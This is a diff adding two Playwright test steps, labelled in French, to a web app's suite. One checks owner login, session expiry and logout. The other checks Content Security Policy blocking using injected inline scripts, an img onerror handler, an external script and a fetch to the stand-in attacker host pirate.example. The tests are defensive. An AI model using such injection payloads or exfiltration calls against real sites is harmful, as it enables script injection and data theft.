@@ -433,6 +433,36 @@ const COURSE = 'La photosynthèse permet aux plantes de fabriquer du sucre avec 
     assert.ok(await p.evaluate(() => document.documentElement.scrollWidth <= innerWidth), 'déborde');
     await p.click('text=Voir un exemple'); await p.click('[data-tab=cours]'); assert.ok(await titre.isVisible(), 'reste visible avec un cahier'); await c.close();
   });
+  await step('propriétaire : mot de passe jamais gardé, connexion finie, déconnexion par le serveur', async () => {
+    let fini = false; const ou = (ok) => () => (fini ? { error: 'unauthorized', status: 401 } : ok), vu = [];
+    const { p, c, calls } = await phone('proprio', { 'admin/ping': ou({ ok: true, ai: true, offer: null }), 'admin/list': ou({ licenses: [], stats: null }), 'admin/logout': { ok: true } }, { seed: { ct_owner_pw: 'ancien-mot-de-passe' } });
+    p.on('request', (r) => { if (r.url().includes('/ct/admin/')) vu.push(r.headers()['x-ct-admin']); });
+    const garde = () => p.evaluate(() => JSON.stringify(localStorage)), entre = async () => { await p.fill('#ownerPass', 'mot-de-passe-essai'); await p.click('#btnLogin'); await p.waitForSelector('#ownerDash:visible'); };
+    assert.doesNotMatch(await garde(), /ancien-mot/);
+    await p.goto(base + '/prop.html'); await p.waitForSelector('#ownerModal:visible'); await entre(); await p.waitForTimeout(100);
+    assert.deepEqual(vu, ['mot-de-passe-essai', 'session']); assert.doesNotMatch(await garde(), /mot-de-passe/);
+    await p.goto(base + '/prop.html'); await p.waitForFunction(() => document.getElementById('badgePlan')?.textContent === 'Propriétaire'); assert.ok(!(await p.isVisible('#ownerModal')));
+    fini = true; await p.click('#badgePlan'); await p.waitForSelector('#ownerLogin:visible'); assert.match(await p.textContent('#toast'), /connexion propriétaire est terminée/);
+    fini = false; await entre();
+    await p.route('**/admin/logout', (r) => r.abort()); await p.click('#btnOwnerOut'); await p.waitForSelector('#toast.bad'); assert.ok(await p.isVisible('#ownerDash'), 'sans réseau : reste connecté'); await p.unroute('**/admin/logout');
+    await p.click('#btnOwnerOut'); await p.waitForSelector('#ownerModal', { state: 'hidden' }); assert.equal(calls.at(-1)[0], 'admin/logout'); assert.doesNotMatch(await garde(), /ct_owner/); await c.close();
+  });
+  await step('code caché : bloqué dans l\'appli et chez le propriétaire, sans gêner nos pages', async () => {
+    const c = await browser.newContext({ serviceWorkers: 'block' }), p = await c.newPage(), refus = [];
+    p.on('console', (m) => { if (/Content Security Policy/i.test(m.text())) refus.push(m.text()); });
+    await p.route('https://pirate.example/**', (r) => r.fulfill({ contentType: 'text/javascript', headers: { 'access-control-allow-origin': '*' }, body: 'window.pirate = "script externe"' }));
+    for (const url of ['/app.html', '/prop.html']) {
+      await p.goto(base + url); await p.waitForSelector('#btnTheme', { state: 'attached' }); await p.waitForTimeout(400); assert.deepEqual(refus, [], url);
+      assert.equal(await p.evaluate(() => document.documentElement.dataset.css), url === '/prop.html' ? '1' : undefined);
+      const vol = await p.evaluate(async () => {
+        const s = document.createElement('script'), e = document.createElement('script'), d = document.createElement('div');
+        s.textContent = 'window.pirate = "script écrit dans la page"'; e.src = 'https://pirate.example/x.js'; d.innerHTML = '<img src="x" onerror="window.pirate = 1">'; document.body.append(s, e, d);
+        return fetch('https://pirate.example/vol').then(() => 'envoyé', () => 'bloqué');
+      });
+      await p.waitForTimeout(300); assert.equal(await p.evaluate(() => window.pirate), undefined, url); assert.equal(vol, 'bloqué'); refus.length = 0;
+    }
+    await c.close();
+  });
   await step('aucune erreur JavaScript', async () => assert.deepEqual(errors, []));
   await browser.close(); srv.close();
 })();
